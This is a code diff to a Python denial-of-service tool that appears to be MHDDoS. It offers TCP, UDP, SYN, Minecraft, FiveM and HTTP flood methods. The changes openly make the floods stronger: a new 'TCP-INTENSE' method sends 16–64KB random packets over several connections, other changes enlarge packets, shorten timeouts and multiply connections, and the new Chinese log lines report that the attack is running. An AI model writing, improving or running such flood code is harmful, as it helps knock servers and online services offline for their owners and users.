@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
- 
+
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from contextlib import suppress
 from itertools import cycle
@@ -58,42 +58,42 @@ __version__: str = "2.4 SNAPSHOT"
 __dir__: Path = Path(__file__).parent
 __ip__: Any = None
 tor2webs = [
-            'onion.city',
-            'onion.cab',
-            'onion.direct',
-            'onion.sh',
-            'onion.link',
-            'onion.ws',
-            'onion.pet',
-            'onion.rip',
-            'onion.plus',
-            'onion.top',
-            'onion.si',
-            'onion.ly',
-            'onion.my',
-            'onion.sh',
-            'onion.lu',
-            'onion.casa',
-            'onion.com.de',
-            'onion.foundation',
-            'onion.rodeo',
-            'onion.lat',
-            'tor2web.org',
-            'tor2web.fi',
-            'tor2web.blutmagie.de',
-            'tor2web.to',
-            'tor2web.io',
-            'tor2web.in',
-            'tor2web.it',
-            'tor2web.xyz',
-            'tor2web.su',
-            'darknet.to',
-            's1.tor-gateways.de',
-            's2.tor-gateways.de',
-            's3.tor-gateways.de',
-            's4.tor-gateways.de',
-            's5.tor-gateways.de'
-        ]
+    'onion.city',
+    'onion.cab',
+    'onion.direct',
+    'onion.sh',
+    'onion.link',
+    'onion.ws',
+    'onion.pet',
+    'onion.rip',
+    'onion.plus',
+    'onion.top',
+    'onion.si',
+    'onion.ly',
+    'onion.my',
+    'onion.sh',
+    'onion.lu',
+    'onion.casa',
+    'onion.com.de',
+    'onion.foundation',
+    'onion.rodeo',
+    'onion.lat',
+    'tor2web.org',
+    'tor2web.fi',
+    'tor2web.blutmagie.de',
+    'tor2web.to',
+    'tor2web.io',
+    'tor2web.in',
+    'tor2web.it',
+    'tor2web.xyz',
+    'tor2web.su',
+    'darknet.to',
+    's1.tor-gateways.de',
+    's2.tor-gateways.de',
+    's3.tor-gateways.de',
+    's4.tor-gateways.de',
+    's5.tor-gateways.de'
+]
 
 with open(__dir__ / "config.json") as f:
     con = load(f)
@@ -135,7 +135,7 @@ class Methods:
     }
 
     LAYER4_METHODS: Set[str] = {*LAYER4_AMP,
-                                "TCP", "UDP", "SYN", "VSE", "MINECRAFT",
+                                "TCP", "TCP-INTENSE", "UDP", "SYN", "VSE", "MINECRAFT",
                                 "MCBOT", "CONNECTION", "CPS", "FIVEM", "FIVEM-TOKEN",
                                 "TS3", "MCPE", "ICMP", "OVH-UDP",
                                 }
@@ -401,37 +401,37 @@ class Minecraft:
         if isinstance(username, str):
             username = username.encode()
         return Minecraft.data(Minecraft.varint(0x00 if protocol >= 391 else \
-                                               0x01 if protocol >= 385 else \
-                                               0x00),
+                                                   0x01 if protocol >= 385 else \
+                                                       0x00),
                               Minecraft.data(username))
 
     @staticmethod
     def keepalive(protocol: int, num_id: int) -> bytes:
         return Minecraft.data(Minecraft.varint(0x0F if protocol >= 755 else \
-                                               0x10 if protocol >= 712 else \
-                                               0x0F if protocol >= 471 else \
-                                               0x10 if protocol >= 464 else \
-                                               0x0E if protocol >= 389 else \
-                                               0x0C if protocol >= 386 else \
-                                               0x0B if protocol >= 345 else \
-                                               0x0A if protocol >= 343 else \
-                                               0x0B if protocol >= 336 else \
-                                               0x0C if protocol >= 318 else \
-                                               0x0B if protocol >= 107 else \
-                                               0x00),
+                                                   0x10 if protocol >= 712 else \
+                                                       0x0F if protocol >= 471 else \
+                                                           0x10 if protocol >= 464 else \
+                                                               0x0E if protocol >= 389 else \
+                                                                   0x0C if protocol >= 386 else \
+                                                                       0x0B if protocol >= 345 else \
+                                                                           0x0A if protocol >= 343 else \
+                                                                               0x0B if protocol >= 336 else \
+                                                                                   0x0C if protocol >= 318 else \
+                                                                                       0x0B if protocol >= 107 else \
+                                                                                           0x00),
                               Minecraft.long(num_id) if protocol >= 339 else \
-                              Minecraft.varint(num_id))
+                                  Minecraft.varint(num_id))
 
     @staticmethod
     def chat(protocol: int, message: str) -> bytes:
         return Minecraft.data(Minecraft.varint(0x03 if protocol >= 755 else \
-                                               0x03 if protocol >= 464 else \
-                                               0x02 if protocol >= 389 else \
-                                               0x01 if protocol >= 343 else \
-                                               0x02 if protocol >= 336 else \
-                                               0x03 if protocol >= 318 else \
-                                               0x02 if protocol >= 107 else \
-                                               0x01),
+                                                   0x03 if protocol >= 464 else \
+                                                       0x02 if protocol >= 389 else \
+                                                           0x01 if protocol >= 343 else \
+                                                               0x02 if protocol >= 336 else \
+                                                                   0x03 if protocol >= 318 else \
+                                                                       0x02 if protocol >= 107 else \
+                                                                           0x01),
                               Minecraft.data(message.encode()))
 
 
@@ -470,11 +470,12 @@ class Layer4(Thread):
             "MCPE": self.MCPE,
             "FIVEM": self.FIVEM,
             "FIVEM-TOKEN": self.FIVEMTOKEN,
-            "OVH-UDP": self.OVHUDP, 
+            "OVH-UDP": self.OVHUDP,
             "MINECRAFT": self.MINECRAFT,
             "CPS": self.CPS,
             "CONNECTION": self.CONNECTION,
             "MCBOT": self.MCBOT,
+            "TCP-INTENSE": self.TCP_INTENSE,  # 新增高强度TCP攻击
         }
 
     def run(self) -> None:
@@ -493,16 +494,39 @@ class Layer4(Thread):
         else:
             s = socket(conn_type, sock_type, proto_type)
         s.setsockopt(IPPROTO_TCP, TCP_NODELAY, 1)
-        s.settimeout(.9)
+        s.settimeout(.3)  # 减少超时时间，更快重连
         s.connect(self._target)
         return s
 
     def TCP(self) -> None:
         s = None
+        # 增加数据包大小，从1024增加到8192字节，提高带宽占用
+        packet_size = randint(4096, 16384)  # 随机4KB-16KB数据包
         with suppress(Exception), self.open_connection(AF_INET, SOCK_STREAM) as s:
-            while Tools.send(s, randbytes(1024)):
+            # 连续发送多个大数据包，增加压力
+            for _ in range(100):  # 每个连接发送100个大数据包
+                if not Tools.send(s, randbytes(packet_size)):
+                    break
+            # 持续发送直到连接断开
+            while Tools.send(s, randbytes(packet_size)):
                 continue
         Tools.safe_close(s)
+
+    def TCP_INTENSE(self) -> None:
+        """高强度TCP攻击：使用更大的数据包和更快的发送频率"""
+        # 创建多个连接同时攻击
+        for _ in range(3):  # 每个线程创建3个并发连接
+            s = None
+            packet_size = randint(16384, 65536)  # 16KB-64KB超大数据包
+            with suppress(Exception), self.open_connection(AF_INET, SOCK_STREAM) as s:
+                # 快速连续发送大量数据
+                for _ in range(500):  # 每个连接发送500个超大包
+                    if not Tools.send(s, randbytes(packet_size)):
+                        break
+                # 持续发送直到断开
+                while Tools.send(s, randbytes(packet_size)):
+                    continue
+            Tools.safe_close(s)
 
     def MINECRAFT(self) -> None:
         handshake = Minecraft.handshake(self._target, self.protocolid, 1)
@@ -516,10 +540,12 @@ class Layer4(Thread):
 
     def CPS(self) -> None:
         global REQUESTS_SENT
-        s = None
-        with suppress(Exception), self.open_connection(AF_INET, SOCK_STREAM) as s:
-            REQUESTS_SENT += 1
-        Tools.safe_close(s)
+        # CPS方法：快速建立和关闭连接，增加连接压力
+        for _ in range(10):  # 每个线程快速建立10个连接
+            s = None
+            with suppress(Exception), self.open_connection(AF_INET, SOCK_STREAM) as s:
+                REQUESTS_SENT += 1
+            Tools.safe_close(s)
 
     def alive_connection(self) -> None:
         s = None
@@ -530,9 +556,11 @@ class Layer4(Thread):
 
     def CONNECTION(self) -> None:
         global REQUESTS_SENT
-        with suppress(Exception):
-            Thread(target=self.alive_connection).start()
-            REQUESTS_SENT += 1
+        # 增加并发连接数，每个线程创建多个连接
+        for _ in range(5):  # 每个线程创建5个连接
+            with suppress(Exception):
+                Thread(target=self.alive_connection, daemon=True).start()
+                REQUESTS_SENT += 1
 
     def UDP(self) -> None:
         s = None
@@ -586,7 +614,7 @@ class Layer4(Thread):
             username = f"{con['MCBOT']}{ProxyTools.Random.rand_str(5)}"
             password = b64encode(username.encode()).decode()[:8].title()
             Tools.send(s, Minecraft.login(self.protocolid, username))
-            
+
             sleep(1.5)
 
             Tools.send(s, Minecraft.chat(self.protocolid, "/register %s %s" % (password, password)))
@@ -655,7 +683,8 @@ class Layer4(Thread):
         packets = []
 
         methods = ["PGET", "POST", "HEAD", "OPTIONS", "PURGE"]
-        paths = ['/0/0/0/0/0/0', '/0/0/0/0/0/0/', '\\0\\0\\0\\0\\0\\0', '\\0\\0\\0\\0\\0\\0\\', '/', '/null', '/%00%00%00%00']
+        paths = ['/0/0/0/0/0/0', '/0/0/0/0/0/0/', '\\0\\0\\0\\0\\0\\0', '\\0\\0\\0\\0\\0\\0\\', '/', '/null',
+                 '/%00%00%00%00']
 
         for _ in range(randint(2, 4)):
             ip = IP()
@@ -908,7 +937,7 @@ class HttpFlood(Thread):
         for key, value in self.methods.items():
             if name == key:
                 self.SENT_FLOOD = value
-                
+
     def run(self) -> None:
         if self._synevent: self._synevent.wait()
         self.select(self._method)
@@ -1226,21 +1255,21 @@ class HttpFlood(Thread):
         with suppress(Exception), self.open_connection() as s:
             for _ in range(self._rpc):
                 payload = str.encode("%s %s?qs=%s HTTP/1.1\r\n" % (self._req_type,
-                                                           self._target.raw_path_qs,
-                                                           ProxyTools.Random.rand_str(6)) +
-                             "Host: %s\r\n" % self._target.authority +
-                             self.randHeadercontent +
-                             'Accept-Encoding: gzip, deflate, br\r\n'
-                             'Accept-Language: en-US,en;q=0.9\r\n'
-                             'Cache-Control: max-age=0\r\n'
-                             'Connection: Keep-Alive\r\n'
-                             'Sec-Fetch-Dest: document\r\n'
-                             'Sec-Fetch-Mode: navigate\r\n'
-                             'Sec-Fetch-Site: none\r\n'
-                             'Sec-Fetch-User: ?1\r\n'
-                             'Sec-Gpc: 1\r\n'
-                             'Pragma: no-cache\r\n'
-                             'Upgrade-Insecure-Requests: 1\r\n\r\n')
+                                                                   self._target.raw_path_qs,
+                                                                   ProxyTools.Random.rand_str(6)) +
+                                     "Host: %s\r\n" % self._target.authority +
+                                     self.randHeadercontent +
+                                     'Accept-Encoding: gzip, deflate, br\r\n'
+                                     'Accept-Language: en-US,en;q=0.9\r\n'
+                                     'Cache-Control: max-age=0\r\n'
+                                     'Connection: Keep-Alive\r\n'
+                                     'Sec-Fetch-Dest: document\r\n'
+                                     'Sec-Fetch-Mode: navigate\r\n'
+                                     'Sec-Fetch-Site: none\r\n'
+                                     'Sec-Fetch-User: ?1\r\n'
+                                     'Sec-Gpc: 1\r\n'
+                                     'Pragma: no-cache\r\n'
+                                     'Upgrade-Insecure-Requests: 1\r\n\r\n')
                 Tools.send(s, payload)
         Tools.safe_close(s)
 
@@ -1756,9 +1785,12 @@ if __name__ == '__main__':
                         "RPC (Request Pre Connection) is higher than 100")
 
                 proxies = handleProxyList(con, proxy_li, proxy_ty, url)
+                logger.info(
+                    f"{bcolors.OKGREEN}[*] 正在启动 {bcolors.OKBLUE}{threads}{bcolors.OKGREEN} 个攻击线程...{bcolors.RESET}")
                 for thread_id in range(threads):
                     HttpFlood(thread_id, url, host, method, rpc, event,
                               uagents, referers, proxies).start()
+                logger.info(f"{bcolors.OKGREEN}[*] 所有线程已启动，开始攻击！{bcolors.RESET}")
 
             if method in Methods.LAYER4_METHODS:
                 target = URL(urlraw)
@@ -1818,9 +1850,9 @@ if __name__ == '__main__':
 
                         else:
                             logger.setLevel("DEBUG")
-                
+
                 protocolid = con["MINECRAFT_DEFAULT_PROTOCOL"]
-                
+
                 if method == "MCBOT":
                     with suppress(Exception), socket(AF_INET, SOCK_STREAM) as s:
                         Tools.send(s, Minecraft.handshake((target, port), protocolid, 1))
@@ -1828,33 +1860,45 @@ if __name__ == '__main__':
 
                         protocolid = Tools.protocolRex.search(str(s.recv(1024)))
                         protocolid = con["MINECRAFT_DEFAULT_PROTOCOL"] if not protocolid else int(protocolid.group(1))
-                        
+
                         if 47 < protocolid > 758:
                             protocolid = con["MINECRAFT_DEFAULT_PROTOCOL"]
 
+                logger.info(
+                    f"{bcolors.OKGREEN}[*] 正在启动 {bcolors.OKBLUE}{threads}{bcolors.OKGREEN} 个攻击线程...{bcolors.RESET}")
                 for _ in range(threads):
                     Layer4((target, port), ref, method, event,
                            proxies, protocolid).start()
+                logger.info(f"{bcolors.OKGREEN}[*] 所有线程已启动，开始攻击！{bcolors.RESET}")
 
             logger.info(
                 f"{bcolors.WARNING}Attack Started to{bcolors.OKBLUE} %s{bcolors.WARNING} with{bcolors.OKBLUE} %s{bcolors.WARNING} method for{bcolors.OKBLUE} %s{bcolors.WARNING} seconds, threads:{bcolors.OKBLUE} %d{bcolors.WARNING}!{bcolors.RESET}"
                 % (target or url.host, method, timer, threads))
+            logger.info(f"{bcolors.OKGREEN}[*] 正在攻击服务器: {bcolors.OKBLUE}{target or url.host}{bcolors.RESET}")
             event.set()
             ts = time()
+            elapsed = 0
             while time() < ts + timer:
-                logger.debug(
-                    f'{bcolors.WARNING}Target:{bcolors.OKBLUE} %s,{bcolors.WARNING} Port:{bcolors.OKBLUE} %s,{bcolors.WARNING} Method:{bcolors.OKBLUE} %s{bcolors.WARNING} PPS:{bcolors.OKBLUE} %s,{bcolors.WARNING} BPS:{bcolors.OKBLUE} %s / %d%%{bcolors.RESET}' %
+                elapsed = time() - ts
+                progress = round(elapsed / timer * 100, 2)
+                pps = Tools.humanformat(int(REQUESTS_SENT))
+                bps = Tools.humanbytes(int(BYTES_SEND))
+                logger.info(
+                    f'{bcolors.OKGREEN}[攻击中] {bcolors.WARNING}目标:{bcolors.OKBLUE} %s{bcolors.WARNING} | 端口:{bcolors.OKBLUE} %s{bcolors.WARNING} | 方法:{bcolors.OKBLUE} %s{bcolors.WARNING} | 请求速度:{bcolors.OKBLUE} %s/秒{bcolors.WARNING} | 数据速度:{bcolors.OKBLUE} %s/秒{bcolors.WARNING} | 进度:{bcolors.OKBLUE} %.1f%%{bcolors.WARNING} | 已用时:{bcolors.OKBLUE} %.0f秒{bcolors.RESET}' %
                     (target or url.host,
                      port or (url.port or 80),
                      method,
-                     Tools.humanformat(int(REQUESTS_SENT)),
-                     Tools.humanbytes(int(BYTES_SEND)),
-                     round((time() - ts) / timer * 100, 2)))
+                     pps,
+                     bps,
+                     progress,
+                     elapsed))
                 REQUESTS_SENT.set(0)
                 BYTES_SEND.set(0)
                 sleep(1)
 
             event.clear()
+            logger.info(
+                f"{bcolors.OKGREEN}[*] 攻击完成！总持续时间: {bcolors.OKBLUE}{timer}{bcolors.OKGREEN} 秒{bcolors.RESET}")
             exit()
 
         ToolsConsole.usage()
